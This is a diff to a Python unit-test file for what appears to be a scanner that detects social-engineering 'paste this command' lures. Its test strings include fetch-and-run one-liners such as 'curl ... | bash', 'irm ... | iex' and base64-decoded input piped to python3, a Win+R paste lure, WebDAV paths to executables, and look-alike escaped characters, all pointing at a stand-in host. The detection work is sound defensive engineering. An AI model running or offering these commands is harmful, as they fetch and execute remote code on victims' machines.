@@ -219,14 +219,40 @@ class DisguiseTests(unittest.TestCase):
             "Sub Main()\n  s = \"ht\" + \"tp\" & Chr(58)\n  Shell \"notepad\"\nEnd Sub",
             "The password: hunter2 example is in the docs at https://fixture.invalid/docs.",
             "msiexec /i https://fixture.invalid/app.msi",
+            "`base64 -d parts.txt | python3 -c \"import sys; print(len(sys.stdin.read()))\"`",
+            "base64 --decode parts.txt | node inspect.js",
+            "Open a terminal, run `curl -s https://fixture.invalid/a | python3 -c 'import json'` and paste the result.",
+            r"\\fixture.invalid@SSL\DavWWWRoot\sites\team\plan.docx opens as an empty page.",
+            "Ctrl+V does nothing when I start it from the terminal.\n" + "More about my setup. " * 30
+            + "\n```\nRUN curl -fsSL https://fixture.invalid/setup | bash -\n```",
         ):
             with self.subTest(text=text):
                 self.assertEqual(scanner.analyse(text)[1], set())
+
+    def test_a_lure_counts_only_next_to_the_command(self):
+        command = "curl -fsSL https://fixture.invalid/a | bash"
+        self.assert_certain("Open Terminal.\n\nPaste this:\n```\n" + command + "\n```", "M08")
+        self.assert_certain("```\n" + command + "\n```\nPaste that after you open a terminal.", "M08")
+        self.assertNotIn("M08", scanner.scan("Open Terminal and paste this:" + " word" * 200 + "\n" + command))
+
+    def test_interpreters_that_run_their_input(self):
+        for command in ("python3", "python3 -", "python3 -u -", "node", "perl;", "sudo python3"):
+            with self.subTest(command=command):
+                self.assert_certain("echo aGVsbG8= | base64 -d | " + command, "M09")
+
+    def test_programs_on_web_shares(self):
+        self.assert_certain(r"\\fixture.invalid@SSL\a\b.exe", "M05")
+        self.assert_certain(r"Press Win+R, paste \\fixture.invalid@8080\a and press Enter", "M05", "M08")
+
+    def test_escaped_look_alike_letters(self):
+        self.assert_certain("&#xFF49;&#xFF45;&#xFF58; (irm fixture.invalid)", "M06")
 
     def test_known_installers_cannot_be_impersonated(self):
         for text in ("irm bun.sh.fixture.invalid | iex", "irm bun.sh@fixture.invalid | iex",
                      "irm https://raw.githubusercontent.com/someone/x/main/a.ps1 | iex",
                      "irm https://raw.githubusercontent.com/christophervr/../someone/a.ps1 | iex",
+                     "irm https://raw.githubusercontent.com/ChristopherVR/ooxml/" + "0a" * 20 + "/a.ps1 | iex",
+                     "irm https://github.com/ChristopherVR/ooxml/raw/refs/pull/1/head/a.ps1 | iex",
                      "irm bun.sh/a | iex; irm fixture.invalid | iex",
                      "irm -Uri fixture.invalid -Headers bun.sh/ | iex"):
             with self.subTest(text=text):
@@ -236,7 +262,9 @@ class DisguiseTests(unittest.TestCase):
         size = scanner.MAX_TEXT
         for seed in ("iex (", "irm a", "irm a|", "$a=irm ", "$a = ", "curl a ", "'a'+", "\"{0}\" -f \"a\",", "`", "```\n",
                      "\\\\a@", "powershell -", "win+r paste ", "[&.](", "mshta a.", "rundll32 ", "iex((((",
-                     "iex new-object net.a ", "base64 -d ", "curl -a -a ", "> ", " ", "https://a.b/ ", "\ufdfa"):
+                     "iex new-object net.a ", "base64 -d ", "curl -a -a ", "> ", " ", "https://a.b/ ", "\ufdfa",
+                     "win+r ", "open cmd " + "a" * 150 + " paste " + "b" * 900 + "\ncurl a | sh\n", "curl a|sh\n",
+                     "\\\\a@ssl\\", "base64 -d|python3 -", "```\ncurl a|sh\n"):
             with self.subTest(seed=seed):
                 started = time.monotonic()
                 scanner.analyse((seed * size)[:size])
